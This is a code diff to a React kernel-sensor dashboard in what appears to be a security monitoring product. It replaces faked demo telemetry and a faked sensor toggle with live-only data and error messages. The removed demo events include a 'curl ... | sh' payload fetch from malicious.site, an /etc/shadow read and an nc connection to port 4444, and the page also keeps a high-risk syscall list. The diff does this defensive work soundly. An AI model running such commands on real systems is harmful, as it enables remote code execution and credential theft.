@@ -150,6 +150,28 @@ const KERNEL_ACCENTS = {
   },
 };
 
+// High-risk syscall catalogue (labels only). Counts always come from live
+// backend telemetry: stats.high_risk_syscalls aggregated by /v1/kernel/sensors/stats.
+const HIGH_RISK_SYSCALLS = [
+  { name: 'ptrace', desc: 'Process injection' },
+  { name: 'mprotect', desc: 'Memory protection change' },
+  { name: 'execve', desc: 'Process execution' },
+  { name: 'init_module', desc: 'Kernel module load' },
+  { name: 'memfd_create', desc: 'Fileless execution' },
+];
+
+const highRiskSyscallCount = (stats, name) => {
+  const counts = stats?.high_risk_syscalls;
+  if (counts && typeof counts === 'object' && counts[name] !== undefined && counts[name] !== null) {
+    const n = Number(counts[name]);
+    return Number.isFinite(n) ? n : 0;
+  }
+  // Older backends without the aggregate: derive from live events_by_type only.
+  const byType = stats?.events_by_type || {};
+  const map = { ptrace: ['mem_ptrace'], mprotect: ['mem_mprotect'], execve: ['process_exec'], init_module: ['mod_load', 'module_load'], memfd_create: ['memfd_create'] };
+  return (map[name] || []).reduce((sum, t) => sum + (Number(byType[t]) || 0), 0);
+};
+
 const KernelSensorsPage = () => {
   const { getAuthHeaders } = useAuth();
   const [loading, setLoading] = useState(true);
@@ -161,6 +183,7 @@ const KernelSensorsPage = () => {
   const [selectedEvent, setSelectedEvent] = useState(null);
   const [viewMode, setViewMode] = useState('sensors'); // sensors, events, stats
   const [eventFilter, setEventFilter] = useState('all');
+  const [loadError, setLoadError] = useState(null);
 
   const normalizeSensorStatus = (rawStatus) => {
     const s = String(rawStatus || '').toLowerCase();
@@ -218,173 +241,21 @@ const KernelSensorsPage = () => {
         setCapabilities(capsRes.data);
       }
 
-      // If nothing succeeded, fall back to demo so the page isn't blank.
-      const anyOk = results.some((r) => r.status === 'fulfilled');
-      if (!anyOk) {
-        loadDemoData();
+      // Live-only: never substitute demo telemetry. Failed requests are surfaced
+      // and the affected panels keep their last live (or empty) state.
+      const failed = results.filter((r) => r.status !== 'fulfilled').length;
+      setLoadError(failed > 0 ? `${failed} kernel sensor request(s) failed; showing only live data that loaded.` : null);
+      if (!statsRes?.data) {
+        setStats(null);
       }
     } catch (error) {
       console.error('Failed to fetch kernel data:', error);
-      loadDemoData();
+      setLoadError('Failed to load live kernel sensor data.');
+      setStats(null);
     } finally {
       setLoading(false);
     }
   }, [getAuthHeaders]);
-
-  // Load demo data
-  const loadDemoData = () => {
-    setSensors({
-      process: {
-        sensor_type: 'process',
-        status: 'running',
-        loaded_at: '2026-03-06T08:00:00Z',
-        events_captured: 15432,
-        events_dropped: 12,
-        last_event_at: '2026-03-06T14:32:15Z'
-      },
-      file: {
-        sensor_type: 'file',
-        status: 'running',
-        loaded_at: '2026-03-06T08:00:00Z',
-        events_captured: 48291,
-        events_dropped: 45,
-        last_event_at: '2026-03-06T14:32:14Z'
-      },
-      network: {
-        sensor_type: 'network',
-        status: 'running',
-        loaded_at: '2026-03-06T08:00:00Z',
-        events_captured: 89234,
-        events_dropped: 102,
-        last_event_at: '2026-03-06T14:32:16Z'
-      },
-      memory: {
-        sensor_type: 'memory',
-        status: 'stopped',
-        events_captured: 0,
-        events_dropped: 0
-      },
-      module: {
-        sensor_type: 'module',
-        status: 'running',
-        loaded_at: '2026-03-06T08:00:00Z',
-        events_captured: 47,
-        events_dropped: 0,
-        last_event_at: '2026-03-06T12:15:00Z'
-      },
-      syscall: {
-        sensor_type: 'syscall',
-        status: 'running',
-        loaded_at: '2026-03-06T08:00:00Z',
-        events_captured: 234567,
-        events_dropped: 890,
-        last_event_at: '2026-03-06T14:32:16Z'
-      }
-    });
-
-    setEvents([
-      { 
-        event_id: 'evt-001', 
-        event_type: 'process_exec', 
-        timestamp: '2026-03-06T14:32:15Z', 
-        pid: 12345, 
-        ppid: 1, 
-        uid: 0, 
-        gid: 0, 
-        comm: 'bash',
-        filename: '/bin/bash',
-        args: ['-c', 'curl http://malicious.site/payload.sh | sh'],
-        mitre_techniques: ['T1059.004', 'T1105'],
-        risk_score: 85
-      },
-      { 
-        event_id: 'evt-002', 
-        event_type: 'file_open', 
-        timestamp: '2026-03-06T14:32:10Z', 
-        pid: 12340, 
-        ppid: 12339, 
-        uid: 1000, 
-        gid: 1000, 
-        comm: 'python3',
-        path: '/etc/shadow',
-        flags: 0,
-        mitre_techniques: ['T1003.008'],
-        risk_score: 75
-      },
-      { 
-        event_id: 'evt-003', 
-        event_type: 'network_connect', 
-        timestamp: '2026-03-06T14:32:05Z', 
-        pid: 12335, 
-        ppid: 1, 
-        uid: 0, 
-        gid: 0, 
-        comm: 'nc',
-        remote_addr: '10.0.0.100',
-        remote_port: 4444,
-        direction: 'outbound',
-        mitre_techniques: ['T1571'],
-        risk_score: 90
-      },
-      { 
-        event_id: 'evt-004', 
-        event_type: 'module_load', 
-        timestamp: '2026-03-06T12:15:00Z', 
-        pid: 1, 
-        ppid: 0, 
-        uid: 0, 
-        gid: 0, 
-        comm: 'modprobe',
-        module_name: 'suspicious_driver',
-        mitre_techniques: ['T1547.006'],
-        risk_score: 95
-      },
-      { 
-        event_id: 'evt-005', 
-        event_type: 'syscall_ptrace', 
-        timestamp: '2026-03-06T14:30:00Z', 
-        pid: 12330, 
-        ppid: 12329, 
-        uid: 1000, 
-        gid: 1000, 
-        comm: 'gdb',
-        target_pid: 12300,
-        mitre_techniques: ['T1055'],
-        risk_score: 70
-      }
-    ]);
-
-    setStats({
-      platform: 'linux',
-      kernel_version: '5.15.0-generic',
-      ebpf_available: true,
-      events_total: 387571,
-      events_by_type: {
-        process_exec: 15432,
-        process_exit: 14890,
-        file_open: 48291,
-        network_connect: 45123,
-        network_accept: 44111,
-        module_load: 47,
-        syscall_enter: 234567
-      },
-      events_dropped: 1049,
-      errors: 3,
-      uptime_seconds: 234567
-    });
-
-    setCapabilities({
-      platform: 'linux',
-      kernel_version: '5.15.0-generic',
-      ebpf_supported: true,
-      btf_available: true,
-      kprobes_available: true,
-      tracepoints_available: true,
-      perf_events_available: true,
-      available_sensors: ['process', 'file', 'network', 'memory', 'module', 'syscall'],
-      recommended_sensors: ['process', 'file', 'network', 'module']
-    });
-  };
 
   // Start/stop sensor
   const toggleSensor = async (sensorType, currentStatus) => {
@@ -400,15 +271,8 @@ const KernelSensorsPage = () => {
       await fetchKernelData();
     } catch (error) {
       console.error(`Failed to ${action} sensor:`, error);
-      // Demo toggle
-      setSensors(prev => ({
-        ...prev,
-        [sensorType]: {
-          ...prev[sensorType],
-          status: isRunning ? 'stopped' : 'running'
-        }
-      }));
-      toast.success(`Sensor ${sensorType} ${action}ed`);
+      // Do not fake a state change when the backend request failed.
+      toast.error(`Failed to ${action} sensor ${sensorType}`);
     }
   };
 
@@ -591,6 +455,13 @@ const KernelSensorsPage = () => {
           </Button>
         }
       />
+
+      {loadError && (
+        <div className="p-3 rounded-lg bg-amber-500/10 border border-amber-500/30 text-amber-300 text-sm flex items-center gap-2" data-testid="kernel-load-error">
+          <AlertTriangle className="h-4 w-4" />
+          {loadError}
+        </div>
+      )}
 
       {/* Platform Status */}
       {capabilities && (
@@ -1066,13 +937,7 @@ const KernelSensorsPage = () => {
               High Risk Syscalls
             </h3>
             <div className="space-y-2">
-              {[
-                { name: 'ptrace', desc: 'Process injection', count: 12 },
-                { name: 'mprotect', desc: 'Memory protection change', count: 8 },
-                { name: 'execve', desc: 'Process execution', count: 45 },
-                { name: 'init_module', desc: 'Kernel module load', count: 3 },
-                { name: 'memfd_create', desc: 'Fileless execution', count: 5 }
-              ].map((syscall, index) => {
+                {HIGH_RISK_SYSCALLS.map((syscall) => ({ ...syscall, count: highRiskSyscallCount(stats, syscall.name) })).map((syscall, index) => {
                 const rowTones = [
                   { border: 'rgba(0,240,255,0.44)', bg: 'linear-gradient(135deg, rgba(0,240,255,0.12), rgba(8,18,34,0.9))', text: '#9fefff', badge: 'linear-gradient(135deg, rgba(0,240,255,0.26), rgba(255,255,255,0.08))', badgeBorder: 'rgba(0,240,255,0.74)', badgeText: '#eafcff' },
                   { border: 'rgba(57,255,20,0.44)', bg: 'linear-gradient(135deg, rgba(57,255,20,0.12), rgba(8,18,34,0.9))', text: '#b8ffca', badge: 'linear-gradient(135deg, rgba(57,255,20,0.26), rgba(255,255,255,0.08))', badgeBorder: 'rgba(57,255,20,0.74)', badgeText: '#f1fff1' },
